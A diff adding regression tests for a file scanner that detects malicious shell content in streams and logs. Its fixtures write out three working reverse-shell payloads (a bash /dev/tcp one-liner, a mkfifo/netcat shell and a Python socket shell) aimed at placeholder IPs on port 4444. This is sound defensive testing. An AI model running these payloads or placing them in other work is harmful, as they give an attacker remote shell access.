@@ -149,5 +149,57 @@ class TestStreamDeepScan(unittest.TestCase):
             self.assertFalse(r_uni["detected"])
 
 
+class TestBlueHardeningStreamRegressions(unittest.TestCase):
+    """Regression coverage for RC-03, RC-04, and RC-05."""
+
+    def test_rc03_rejects_symlink_and_fifo_without_blocking(self) -> None:
+        import os
+        import time
+
+        with tempfile.TemporaryDirectory() as td:
+            target = Path(td) / "real.sh"
+            target.write_bytes(b"#!/bin/bash\nbash -i >& /dev/tcp/198.51.100.1/4444 0>&1\n")
+            sym = Path(td) / "link.sh"
+            sym.symlink_to(target)
+            s_res = stream.stream_deep_scan(sym, power="ac")
+            self.assertEqual(s_res["bytes_scanned"], 0)
+            self.assertIn("file:not_regular", s_res["limits"])
+
+            fifo = Path(td) / "pipe.fifo"
+            os.mkfifo(fifo)
+            t0 = time.perf_counter()
+            f_res = stream.stream_deep_scan(fifo, power="ac")
+            self.assertLess(time.perf_counter() - t0, 1.0)
+            self.assertEqual(f_res["bytes_scanned"], 0)
+            self.assertIn("file:not_regular", f_res["limits"])
+
+    def test_rc04_anchor_priority_defeats_decoy_curl_flood(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            p = Path(td) / "flood.log"
+            chunks = [
+                (b"# use curl https://docs.example/item\n" + b"x" * 131000) for _ in range(20)
+            ]
+            chunks.append(b"mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 198.51.100.99 4444 >/tmp/f\n")
+            p.write_bytes(b"".join(chunks))
+            res = stream.stream_deep_scan(p, power="ac", block_size=65536)
+            self.assertTrue(res["detected"])
+
+    def test_rc05_carved_backward_window_catches_mid_script_py_revshell(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            p = Path(td) / "split.log"
+            prefix = b"2026-12-27 INFO startup ok\n" * 7300
+            pay = (
+                b"import socket, os, subprocess\n"
+                b"s = socket.socket()\n"
+                b"s.connect(('198.51.100.55', 4444))\n"
+                b"os.dup2(s.fileno(), 0); os.dup2(s.fileno(), 1)\n"
+                b"subprocess.call(['/bin/sh', '-i'])\n"
+            )
+            p.write_bytes(prefix + pay + b"\n" * 1024)
+            res = stream.stream_deep_scan(p, power="battery", block_size=65536)
+            self.assertTrue(res["detected"])
+            self.assertGreaterEqual(res["score"], 6.0)
+
+
 if __name__ == "__main__":
     unittest.main()
